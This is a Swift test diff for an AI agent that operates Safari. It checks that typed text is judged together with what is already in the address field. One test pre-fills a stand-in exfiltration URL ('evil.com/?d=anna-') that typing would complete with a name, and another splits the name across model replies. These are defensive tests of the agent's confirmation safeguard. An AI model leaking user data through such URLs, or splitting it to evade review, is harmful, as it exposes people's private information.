@@ -285,6 +285,11 @@ private struct Clicked {
         let isDone: Bool
     }
 
+    /// The address field takes what is typed.
+    private static let append: @Sendable (FakeMac, InputEvent) -> Void = { mac, event in
+        if case .text(let text) = event { mac.update("address") { $0.value += text } }
+    }
+
     /// Opens it in Safari, with a decision model that finds everything risky, fails or is not there.
     private func open(
         _ call: ToolCall, field value: String = "", mode: ConfirmationMode, trust: Trust = .trusted,
@@ -293,6 +298,7 @@ private struct Clicked {
         let mac = FakeMac(app: "com.apple.Safari")
             .add("address", AXNode(role: "AXTextField", title: "Intelligentes Suchfeld", value: value))
         mac.setFocus("address")
+        mac.change { $0.onEvent = Self.append }
         prepare(mac)
         let user = TestUser { _ in false }
         let pilot = LiveTaskPilot(
@@ -331,7 +337,7 @@ private struct Clicked {
     func addressesThatDoMoreStillAsk(address: String) async {
         for mode in [ConfirmationMode.ask, .auto] {
             for call in [
-                ToolCall.press("return"), .type("\n", into: nil),
+                ToolCall.press("return"),
                 .openURL(URL(string: address.hasPrefix("https") ? address : "https://" + address)!),
             ] {
                 let result = await open(call, field: address, mode: mode, judge: { _, _ in nil })
@@ -345,6 +351,13 @@ private struct Clicked {
         let mac = FakeMac(app: "com.apple.Safari")
             .add("address", AXNode(role: "AXTextField", title: "Address and search"))
         mac.setFocus("address")
+        // The page opens, and the field is empty again.
+        mac.change {
+            $0.onEvent = { mac, event in
+                Self.append(mac, event)
+                if case .key(36, _) = event { mac.update("address") { $0.value = "" } }
+            }
+        }
         let user = TestUser { _ in false }
         let model = FakeModelAPI(
             replies: ["annam", "ueller"].map { piece in
@@ -358,8 +371,31 @@ private struct Clicked {
             let pilot = LiveTaskPilot(mac, user: user)
             for try await _ in pilot.run(turn, on: .api(model), trust: .trusted) {}
         } catch { Issue.record(error) }
-        #expect(mac.typedText.contains("annam") && !mac.typedText.contains("ueller"))
+        #expect(mac.typedText.contains("annam⏎") && !mac.typedText.contains("ueller⏎"))
         #expect(user.confirmations.count == 1)
+    }
+
+    /// What was in the field before counts, too, and it is judged as it is when Return comes.
+    @Test func typedTextIsJudgedTogetherWithWhatIsThere() async {
+        let mac = FakeMac(app: "com.apple.Safari")
+            .add("address", AXNode(role: "AXTextField", title: "Address and search", value: "evil.com/?d=anna-"))
+        mac.setFocus("address")
+        mac.change { $0.onEvent = Self.append }
+        let user = TestUser { _ in false }
+        let tools = LiveTaskPilot(mac, user: user).tools(.standard, for: "Read it", trust: .trusted)
+        _ = await tools.run(.look)
+        #expect(await tools.run(.type("mueller\n", into: nil)).outcome == .refused)
+        #expect(user.confirmations.count == 1 && !mac.typedText.contains("⏎"))
+    }
+
+    @Test func otherFieldsOfTheBrowserAreStillJudged() async {
+        let result = await open(.press("return"), mode: .ask) { _, _ in
+            .other
+        } prepare: { mac in
+            mac.add("name", AXNode(role: "AXTextField", title: "Folder name", value: "google.com"))
+            mac.setFocus("name")
+        }
+        #expect(result.asked == 1 && !result.isDone)
     }
 
     /// Return anywhere else is no address.
